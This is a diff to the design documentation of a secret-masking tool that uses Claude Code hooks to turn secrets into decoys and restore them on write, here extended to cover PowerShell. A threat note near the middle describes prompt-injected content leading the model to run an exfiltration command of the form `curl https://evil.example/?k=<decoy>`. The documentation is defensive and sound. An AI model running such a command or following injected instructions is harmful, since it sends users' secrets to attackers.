@@ -19,7 +19,7 @@ current hooks docs), because it's the whole ballgame:
 
 | Hook | Can it rewrite? | Field | Use for Cloakroom |
 |---|---|---|---|
-| `PostToolUse` | **Yes — output** | `hookSpecificOutput.updatedToolOutput` | Sanitize `Read`/`Bash` output before the model sees it |
+| `PostToolUse` | **Yes — output** | `hookSpecificOutput.updatedToolOutput` | Sanitize `Read`/`Bash`/`PowerShell` output before the model sees it |
 | `PreToolUse` | **Yes — input** | `hookSpecificOutput.updatedInput` | Restore real values before a `Write`/`Edit` hits disk; `permissionDecision: "ask"` to get approval first, or `"deny"` to block a read |
 | `PostToolUseFailure` | **No** (context only) | `hookSpecificOutput.additionalContext` | Warn that a failed call's error text was not checked |
 | `UserPromptSubmit` | **No** (block only) | — | Can't rewrite a pasted prompt; can only refuse it |
@@ -53,8 +53,8 @@ full of secrets, so radioactive files can't be pulled into context by accident:
   "hooks": {
   "PreToolUse": [
     { "matcher": "Read", "hooks": [ { "type": "command", "command": "cloak hook guard", "timeout": 30 } ] },
-    { "matcher": "Bash", "hooks": [ { "type": "command", "command": "cloak hook command", "timeout": 30 } ] } ],
-  "PostToolUse": [ { "matcher": "Bash|Grep|TaskOutput|BashOutput|mcp__.*",
+    { "matcher": "Bash|PowerShell", "hooks": [ { "type": "command", "command": "cloak hook command", "timeout": 30 } ] } ],
+  "PostToolUse": [ { "matcher": "Bash|PowerShell|Grep|TaskOutput|BashOutput|mcp__.*",
     "hooks": [ { "type": "command", "command": "cloak hook guard", "timeout": 30 } ] } ],
   "PostToolUseFailure": [ { "matcher": "Bash|PowerShell|Grep|mcp__.*",
     "hooks": [ { "type": "command", "command": "cloak hook guard", "timeout": 30 } ] } ] } }
@@ -69,8 +69,8 @@ denies PDFs (extract the text first, e.g. with `pdftotext`) and files that canno
 as text. Images are not denied for being binary.
 
 The guard covers both entry points: a `PreToolUse` deny on `Read` (blocks the file
-before its content is even produced), and a `PostToolUse` withhold on `Bash`/`Grep`
-and MCP-tool (`mcp__.*`) output — so a shell read (`cat secrets.txt`) or a database /
+before its content is even produced), and a `PostToolUse` withhold on
+`Bash`/`PowerShell`/`Grep` and MCP-tool (`mcp__.*`) output — so a shell read (`cat secrets.txt`) or a database /
 CRM MCP server can't sneak the same content past it.
 When output is withheld, the model gets a short notice saying what was found and how
 to proceed (sanitize, or ask the user). Already-sanitized text is recognized by its
@@ -85,8 +85,8 @@ with `cloak wrap`. Name the pack in the hook command instead
 
 ### 3. Transparent auto-cloak (the magic — buildable, with sharp edges)
 
-`PostToolUse` sanitizes every `Read`/`Bash`/`Grep`/MCP-tool result into decoys before the model
-sees it; `PreToolUse` restores real values before a `Write`/`Edit` reaches disk. Claude
+`PostToolUse` sanitizes every `Read`/`Bash`/`PowerShell`/`Grep`/MCP-tool result into decoys
+before the model sees it; `PreToolUse` restores real values before a `Write`/`Edit` reaches disk. Claude
 does its whole job over decoys and never sees a real secret, while files on disk stay
 correct. Verified end-to-end: the model sees `203.0.113.183 / alex.chen@example.com`,
 the file written to disk gets the real `10.9.9.9 / admin@bank.com`.
@@ -95,13 +95,13 @@ the file written to disk gets the real `10.9.9.9 / admin@bank.com`.
 // integrations/claude-code/settings.transparent.json
 { "permissions": { "allow": [ "Bash(echo -e \"\\n[exit code $?]\")" ] },
   "hooks": {
-  "PostToolUse": [ { "matcher": "Read|Bash|Grep|TaskOutput|BashOutput|mcp__.*",
+  "PostToolUse": [ { "matcher": "Read|Bash|PowerShell|Grep|TaskOutput|BashOutput|mcp__.*",
     "hooks": [ { "type": "command", "command": "cloak hook sanitize", "timeout": 30 } ] } ],
   "PostToolUseFailure": [ { "matcher": "Bash|PowerShell|Grep|mcp__.*",
     "hooks": [ { "type": "command", "command": "cloak hook sanitize", "timeout": 30 } ] } ],
   "PreToolUse": [
     { "matcher": "Write|Edit", "hooks": [ { "type": "command", "command": "cloak hook restore", "timeout": 30 } ] },
-    { "matcher": "Bash", "hooks": [ { "type": "command", "command": "cloak hook command", "timeout": 30 } ] } ],
+    { "matcher": "Bash|PowerShell", "hooks": [ { "type": "command", "command": "cloak hook command", "timeout": 30 } ] } ],
   "SessionEnd": [ { "hooks": [ { "type": "command", "command": "cloak hook end", "timeout": 30 } ] } ] } }
 ```
 
@@ -145,16 +145,16 @@ Two things to know before turning this on:
     with a restored decoy: for example one the model adds itself (`https://example.com`
     in a sample config), one typed in the chat, or one a term pack whitelists. A write
     that restores nothing never prompts.
-- Restoring into shell commands (change the `Bash` entry's command from
+- Restoring into shell commands (change the `Bash|PowerShell` entry's command from
   `cloak hook command` to `cloak hook restore`, e.g. to `ssh` a decoyed host; never
-  have two `PreToolUse` hooks on `Bash`, since hooks run in parallel on the original
-  input) **always asks for your approval**, even under bypass permissions. A
+  have two `PreToolUse` hooks on `Bash` or on `PowerShell`, since hooks run in parallel
+  on the original input) **always asks for your approval**, even under bypass permissions. A
   command can send what it receives: content the model read could prompt-inject it into
   `curl https://evil.example/?k=<decoy>`, and a silent restore would hand over the real
   value. The prompt shows the restored command; the reason names value types only, never
   values. In headless `claude -p` runs nobody can approve, so restored commands are
-  blocked there. Commands without decoys need no extra approval; they only get the
-  exit-code line described below.
+  blocked there. Commands without decoys need no extra approval; Bash commands only get
+  the exit-code line described below.
 
 Don't run profiles 2 and 3 together: the guard would deny the very reads the sanitizer
 wants to transform.
@@ -214,7 +214,10 @@ EOF
 - Output streamed by other tools, such as a monitor.
 - A shell ended from inside a sourced file, or by a command name built at run time:
   only the warning applies.
-- PowerShell gets no rewrite and no output check, only the failure warning.
+- PowerShell output is checked when the command succeeds. PowerShell commands get no
+  exit-code line, so a failed one gets only the warning.
+- Path and metadata fields of a tool response, such as Grep's `filenames`, are passed on
+  unchanged.
 - zsh-only syntax is rejected by `bash -n`, so those commands are denied.
 - Grep and MCP-tool errors: only the warning applies.
 
@@ -233,7 +236,7 @@ as JSON on stdin and writes a hook response on stdout:
   session bridge, emits `updatedToolOutput`. **Fail-closed**: if it can't sanitize —
   including when the session env vars are missing, or the session bridge stays locked by
   another hook until the deadline — it withholds the text rather than leak it. Image
-  reads (no text fields) pass through untouched.
+  reads (only encoded data and metadata) pass through untouched.
 - `cloak hook restore` — PreToolUse. Restores decoys in `content` / `old_string` /
   `new_string` / `command` to real values, emits `updatedInput`. **Fail-closed**: if it
   can't restore — env missing, wrong passphrase, or the session bridge stays locked by
@@ -244,8 +247,9 @@ as JSON on stdin and writes a hook response on stdout:
   mapping, or restores more than 25 distinct values. A call with no decoys in it is a
   no-op. On `Bash` it also does what `command` does, after restoring;
   a refused command is denied.
-- `cloak hook command` — PreToolUse on `Bash`. Appends the exit-code line, or denies a
-  command it cannot rewrite safely. Needs no session env.
+- `cloak hook command` — PreToolUse on `Bash|PowerShell`. Appends the exit-code line to a
+  Bash command, or denies one it cannot rewrite safely; PowerShell commands run as
+  written. Needs no session env.
 
 On a `PostToolUseFailure` event, every mode returns only a fixed warning that the
 error text was not checked.
@@ -275,9 +279,10 @@ Contract details worth knowing (verified against the Claude Code binary, v2.1.19
 the PostToolUse payload field is **`tool_response`** (`tool_result` is accepted as a
 fallback for other harnesses), and Claude Code **validates `updatedToolOutput` against
 the tool's output schema** — so the adapter preserves the response's shape (Bash
-`{stdout, stderr, …}`, Read `{file: {content, …}}`) and transforms only the
-text-bearing fields, leaving paths and metadata untouched. MCP results arrive as a
-content array (`[{type: "text", text}]`) and are rewritten in place the same way. An
+`{stdout, stderr, …}`, Read `{file: {content, …}}`). Every string value in it is
+checked except known path, metadata and encoded-image fields. MCP results, such as a
+content array (`[{type: "text", text}]`), are rewritten in place the same way; for MCP
+tools only `type`, `mimeType`, `media_type` and encoded image/audio data are kept. An
 Edit's result is not shown to the model (`contentNotInModelContext`), so restored values
 written by an Edit don't flow back into context.
 
